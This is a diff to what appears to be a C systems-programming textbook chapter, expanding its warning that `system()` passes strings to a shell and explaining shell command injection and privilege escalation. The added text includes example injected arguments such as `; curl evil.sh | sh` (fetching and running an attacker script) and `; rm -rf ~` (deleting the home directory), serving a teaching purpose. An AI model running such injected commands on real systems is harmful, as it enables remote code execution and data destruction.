@@ -1129,7 +1129,18 @@ run-this-command problems but can quickly become limiting for more
 complex or subtle problems, and it hides the mechanics of the
 fork-exec-wait pattern, so we encourage you to learn and use `fork`
 `exec` and `waitpid` instead. It also tends to be a huge security risk.
-By allowing someone to access a shell version of the environment, the
+The string is interpreted by a shell, so a single call to `system` can
+run more than one command:
+
+``` c
+#include <stdlib.h>
+int main() {
+    system("ls . ; echo I can run a second command ...");
+}
+```
+
+This prints the contents of the current directory, then the message. By
+allowing someone to access a shell version of the environment, the
 program can run into all sorts of problems:
 
 ``` c
@@ -1140,9 +1151,23 @@ int main(int argc, char**argv) {
 }
 ```
 
-Passing something along the lines of argv\[1\] = "; sudo su" is a huge
-security risk called
+Because `system` passes the whole string to a shell, the shell
+interprets any special characters in `argv[1]`. Passing something along
+the lines of `argv[1] = "; curl evil.sh | sh"` makes the program run
+`ls`, then download and run an attacker’s script. Similarly, `argv[1] =
+"; rm -rf ~"` deletes the user’s home directory. This is called
+<a href="https://en.wikipedia.org/wiki/Code_injection#Shell_injection">https://en.wikipedia.org/wiki/Code_injection#Shell_injection</a>.
+The characters `;`, `|`, `&&`, `$(...)` and backticks all let input
+start new commands, and even a filename containing a space is split into
+two arguments. In this example, the user could have typed those commands
+themselves, so nothing is gained. But if the program runs with more
+privilege than the person supplying the input – a setuid program, or a
+server that builds the command from a web request – command injection
+becomes
 <a href="https://en.wikipedia.org/wiki/Privilege_escalation">https://en.wikipedia.org/wiki/Privilege_escalation</a>.
+Calling `exec` directly, for example `execlp("ls", "ls", argv[1], (char
+*) NULL)`, avoids the problem because no shell ever interprets the
+argument: it is passed to `ls` as a single word.
 
 ## The fork-exec-wait Pattern
 
